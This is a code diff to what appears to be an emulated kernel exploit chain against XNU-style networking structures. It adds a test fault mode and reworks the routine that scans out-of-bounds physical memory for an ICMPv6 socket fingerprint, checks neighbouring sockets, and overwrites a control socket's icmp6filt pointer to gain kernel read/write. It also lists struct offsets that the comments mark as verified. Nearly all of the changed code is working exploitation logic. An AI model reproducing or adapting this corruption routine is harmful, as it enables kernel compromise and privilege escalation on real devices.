@@ -75,7 +75,8 @@ OFF_INPCB_SOCKET = 0x40
 OFF_INPCB_GENCNT = 0x78         # verified: inpcb+0x78 store (E15)
 OFF_INPCB_ICMP6FILT = 0x148     # verified: ldr x8,[x8,#0x148] (E15)
 OFF_INPCB_CKSUM = 0x150         # verified: the 0x0000ffffffffffff marker
-OFF_INPCB_HOPS = 0x152
+OFF_INPCB_HOPS = 0x154          # inp6_hops (verified: strh w8,[x19,#0x154])
+OFF_INPCB_IFINDEX = 0x156      # inp6_ifindex (never written -> 0)
 INPCB_SIZE = 0x1A0
 
 # struct socket
@@ -364,13 +365,22 @@ class OurSwordEmu:
             # neighbour of each of our inpcbs is not one of ours
             foreign = self.heap_alloc(INPCB_SIZE)
             self.kernel.write_u64(foreign + OFF_INPCB_GENCNT, 0xBAADB00B)
+        one_foreign = None
+        if self.fault == "one-foreign":
+            # only the first of our inpcbs gets a foreign newer neighbour, so
+            # the chain has to reject that candidate and continue with the
+            # next one
+            one_foreign = self.heap_alloc(INPCB_SIZE)
+            self.kernel.write_u64(one_foreign + OFF_INPCB_GENCNT, 0xBAADB00B)
         for i, pcb in enumerate(self.inpcbs):
             if i + 1 < n:
                 newer = self.inpcbs[i + 1]
-                if foreign is not None:
+                splice = foreign if foreign is not None else (
+                    one_foreign if (one_foreign is not None and i == 0) else None)
+                if splice is not None:
                     self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV,
-                                          foreign + OFF_INPCB_LIST_NEXT)
-                    self.kernel.write_u64(foreign + OFF_INPCB_LIST_NEXT, pcb)
+                                          splice + OFF_INPCB_LIST_NEXT)
+                    self.kernel.write_u64(splice + OFF_INPCB_LIST_NEXT, pcb)
                 else:
                     self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV,
                                           newer + self._le_next_slot())
@@ -618,100 +628,156 @@ class Chain:
         emu = self.emu
         marker = struct.pack("<Q", 0x0000FFFFFFFFFFFF)
 
-        search_start_idx = 0
-        target_found = False
-        pcb_start_offset = 0
-        target_gencnt = 0
-        control_idx = 0
+        rejected: List[int] = []
 
-        # Every candidate is validated; a candidate that does not belong to us
-        # is skipped instead of aborting the search.
-        while search_start_idx < OOB_SIZE:
-            found = bytes(read_buffer).find(self.executable_name, search_start_idx)
-            if found < 0:
+        for _pass in range(16):
+            if _pass > 0:
+                # the heap moves between reads, so every attempt starts from a
+                # fresh view of the window
+                emu.physical_oob_read(read_buffer, offset, OOB_SIZE)
+
+            target_found = False
+            pcb_start_offset = 0
+            target_gencnt = 0
+            control_idx = 0
+
+            # The fingerprint of a fresh ICMPv6 datagram socket: inp6_cksum =
+            # -1, inp6_hops = -1, inp6_ifindex = 0.  No process name needed.
+            search_start_idx = 0
+            while search_start_idx + 8 <= OOB_SIZE:
+                found = bytes(read_buffer).find(marker, search_start_idx)
+                if found < 0:
+                    break
+                search_start_idx = found + 1
+                if found < OFF_INPCB_ICMP6FILT + 0x8:
+                    continue
+
+                candidate_start = found - (OFF_INPCB_ICMP6FILT + 0x8)
+                candidate_gencnt = struct.unpack_from("<Q", read_buffer,
+                                                      candidate_start + OFF_INPCB_GENCNT)[0]
+                try:
+                    candidate_idx = self.socket_pcb_ids.index(candidate_gencnt)
+                except ValueError:
+                    # a foreign or already freed inpcb
+                    continue
+                if candidate_idx + 1 >= len(self.socket_pcb_ids):
+                    # the last sprayed socket has no newer neighbour to borrow
+                    continue
+                if candidate_gencnt in self.target_inp_gencnt:
+                    # an old PCB page we already used
+                    continue
+                if candidate_gencnt in rejected:
+                    continue
+
+                filter_ptr = struct.unpack_from("<Q", read_buffer,
+                                                candidate_start + OFF_INPCB_ICMP6FILT)[0]
+                if filter_ptr <= 0xFFFFF00000000000:
+                    # not a live inpcb with an allocated filter
+                    continue
+
+                pcb_start_offset = candidate_start
+                target_gencnt = candidate_gencnt
+                control_idx = candidate_idx
+                target_found = True
                 break
-            filter_found = bytes(read_buffer[:found]).rfind(marker)
-            if filter_found < 0 or filter_found < OFF_INPCB_ICMP6FILT + 0x8:
-                search_start_idx = found + 1
+
+            if not target_found:
+                return False
+
+            # inp_list.le_prev points at the previous entry's le_next; new inpcbs
+            # are inserted at the head, so this yields the *newer* neighbour.
+            le_prev = struct.unpack_from("<Q", read_buffer,
+                                         pcb_start_offset + OFF_INPCB_LIST_PREV)[0]
+            neighbour = le_prev - OFF_INPCB_LIST_NEXT
+            if neighbour <= 0xFFFFF00000000000:
+                rejected.append(target_gencnt)
+                continue
+            original_filter = struct.unpack_from("<Q", read_buffer,
+                                                 pcb_start_offset + OFF_INPCB_ICMP6FILT)[0]
+
+            # Probe (read-only): aim the control socket's filter at the
+            # neighbour's inp_gencnt and read it back with getsockopt.  Nothing
+            # is written into the neighbour this way.
+            write_buffer[:] = read_buffer
+            struct.pack_into("<Q", write_buffer,
+                             pcb_start_offset + OFF_INPCB_ICMP6FILT,
+                             neighbour + OFF_INPCB_GENCNT)
+            if not self._oob_write_until(read_buffer, write_buffer, offset,
+                                         pcb_start_offset + OFF_INPCB_ICMP6FILT,
+                                         neighbour + OFF_INPCB_GENCNT):
+                self.log("    probe write did not land")
+                rejected.append(target_gencnt)
                 continue
 
-            candidate_start = filter_found - (OFF_INPCB_ICMP6FILT + 0x8)
-            candidate_gencnt = struct.unpack_from("<Q", read_buffer,
-                                                  candidate_start + OFF_INPCB_GENCNT)[0]
-            try:
-                candidate_idx = self.socket_pcb_ids.index(candidate_gencnt)
-            except ValueError:
-                # a foreign or already freed inpcb
-                search_start_idx = found + 1
+            sock = emu.fileport_makefd(self.socket_ports[control_idx])
+            errno, data = emu.getsockopt_filter(sock, 0x20)
+            neighbour_gencnt = 0
+            if errno == 0 and len(data) >= 8:
+                neighbour_gencnt = struct.unpack_from("<Q", data, 0)[0]
+            if neighbour_gencnt != self.socket_pcb_ids[control_idx + 1]:
+                self.log(f"    list neighbour is not our rw socket "
+                         f"({neighbour_gencnt:#x} != "
+                         f"{self.socket_pcb_ids[control_idx + 1]:#x}), "
+                         f"restoring and trying the next candidate")
+                write_buffer[:] = read_buffer
+                struct.pack_into("<Q", write_buffer,
+                                 pcb_start_offset + OFF_INPCB_ICMP6FILT, original_filter)
+                self._oob_write_until(read_buffer, write_buffer, offset,
+                                      pcb_start_offset + OFF_INPCB_ICMP6FILT,
+                                      original_filter)
+                rejected.append(target_gencnt)
                 continue
-            if candidate_idx + 1 >= len(self.socket_pcb_ids):
-                # the last sprayed socket has no newer neighbour to borrow
-                search_start_idx = found + 1
+
+            # the real corruption: repoint the control socket's icmp6filt at
+            # the rw socket's icmp6filt
+            write_buffer[:] = read_buffer
+            struct.pack_into("<Q", write_buffer,
+                             pcb_start_offset + OFF_INPCB_ICMP6FILT,
+                             neighbour + OFF_INPCB_ICMP6FILT)
+            struct.pack_into("<Q", write_buffer,
+                             pcb_start_offset + OFF_INPCB_ICMP6FILT + 8, 0)
+            if not self._oob_write_until(read_buffer, write_buffer, offset,
+                                         pcb_start_offset + OFF_INPCB_ICMP6FILT,
+                                         neighbour + OFF_INPCB_ICMP6FILT):
+                self.log("    corruption write did not land")
+                rejected.append(target_gencnt)
                 continue
-            if candidate_gencnt in self.target_inp_gencnt:
-                search_start_idx = found + 1
-                continue
 
-            pcb_start_offset = candidate_start
-            target_gencnt = candidate_gencnt
-            control_idx = candidate_idx
-            target_found = True
-            break
+            self.target_inp_gencnt.append(target_gencnt)
+            self.rw_socket_pcb = neighbour
 
-        if not target_found:
-            return False
+            errno, data = emu.getsockopt_filter(sock, 0x20)
+            if errno != 0:
+                return False
+            if struct.unpack_from("<Q", data, 0)[0] == 0xFFFFFFFFFFFFFFFF:
+                return False
 
-        self.target_inp_gencnt.append(target_gencnt)
+            self.control_socket = sock
+            self.rw_socket = emu.fileport_makefd(self.socket_ports[control_idx + 1])
+            self.control_idx = control_idx
 
-        # inp_list.le_prev points at the previous entry's le_next; new inpcbs
-        # are inserted at the head, so this yields the *newer* neighbour.
-        le_prev = struct.unpack_from("<Q", read_buffer,
-                                     pcb_start_offset + OFF_INPCB_LIST_PREV)[0]
-        inp_list_next_pointer = le_prev - OFF_INPCB_LIST_NEXT
-        self.rw_socket_pcb = inp_list_next_pointer
+            # The repointed filter field has to belong to our own rw socket.  If
+            # the newer list neighbour belonged to another process, the primitive
+            # would read and write that process' filter buffer instead of ours.
+            readback = self.early_kread64(self.rw_socket_pcb + OFF_INPCB_GENCNT)
+            if readback != self.socket_pcb_ids[control_idx + 1]:
+                self.log("    list neighbour is not our rw socket, aborting")
+                self.control_socket = -1
+                self.rw_socket = -1
+                return False
+            return True
 
-        write_buffer[:] = read_buffer
-        struct.pack_into("<Q", write_buffer,
-                         pcb_start_offset + OFF_INPCB_ICMP6FILT,
-                         inp_list_next_pointer + OFF_INPCB_ICMP6FILT)
-        struct.pack_into("<Q", write_buffer,
-                         pcb_start_offset + OFF_INPCB_ICMP6FILT + 8, 0)
+        return False
 
-        # write it back and verify
+    def _oob_write_until(self, read_buffer: bytearray, write_buffer: bytearray,
+                         offset: int, field_offset: int, value: int) -> bool:
+        """Write the window back until the eight bytes at field_offset match."""
         for _ in range(8):
-            emu.physical_oob_write(bytes(write_buffer), offset, OOB_SIZE)
-            emu.physical_oob_read(read_buffer, offset, OOB_SIZE)
-            new_filter = struct.unpack_from("<Q", read_buffer,
-                                            pcb_start_offset + OFF_INPCB_ICMP6FILT)[0]
-            if new_filter == inp_list_next_pointer + OFF_INPCB_ICMP6FILT:
-                break
-        else:
-            return False
-
-        if control_idx + 1 >= len(self.socket_ports):
-            return False
-
-        sock = emu.fileport_makefd(self.socket_ports[control_idx])
-        errno, data = emu.getsockopt_filter(sock, 0x20)
-        if errno != 0:
-            return False
-        if struct.unpack_from("<Q", data, 0)[0] == 0xFFFFFFFFFFFFFFFF:
-            return False
-
-        self.control_socket = sock
-        self.rw_socket = emu.fileport_makefd(self.socket_ports[control_idx + 1])
-        self.control_idx = control_idx
-
-        # The repointed filter field has to belong to our own rw socket.  If
-        # the newer list neighbour belonged to another process, the primitive
-        # would read and write that process' filter buffer instead of ours.
-        neighbour_gencnt = self.early_kread64(self.rw_socket_pcb + OFF_INPCB_GENCNT)
-        if neighbour_gencnt != self.socket_pcb_ids[control_idx + 1]:
-            self.log("    list neighbour is not our rw socket, aborting")
-            self.control_socket = -1
-            self.rw_socket = -1
-            return False
-        return True
+            self.emu.physical_oob_write(bytes(write_buffer), offset, OOB_SIZE)
+            self.emu.physical_oob_read(read_buffer, offset, OOB_SIZE)
+            if struct.unpack_from("<Q", read_buffer, field_offset)[0] == value:
+                return True
+        return False
 
     # -- step 3: the 32 byte primitive --------------------------------------
 
@@ -858,11 +924,11 @@ class Chain:
                    self.control_socket_pcb != 0,
                    f"controlSocketPcb={self.control_socket_pcb:#x}")
 
-        # the derived control pcb must be the inpcb the oracle pointed at
+        # the derived control pcb must be the inpcb the marker pointed at
         derived_gencnt = self.early_kread64(self.control_socket_pcb + OFF_INPCB_GENCNT)
         expected_gencnt = (self.socket_pcb_ids[self.control_idx]
                            if 0 <= self.control_idx < len(self.socket_pcb_ids) else 0)
-        self.stage("derived control pcb is the inpcb the oracle found",
+        self.stage("derived control pcb is the inpcb the marker found",
                    derived_gencnt == expected_gencnt,
                    f"derived={derived_gencnt:#x} expected={expected_gencnt:#x}")
 
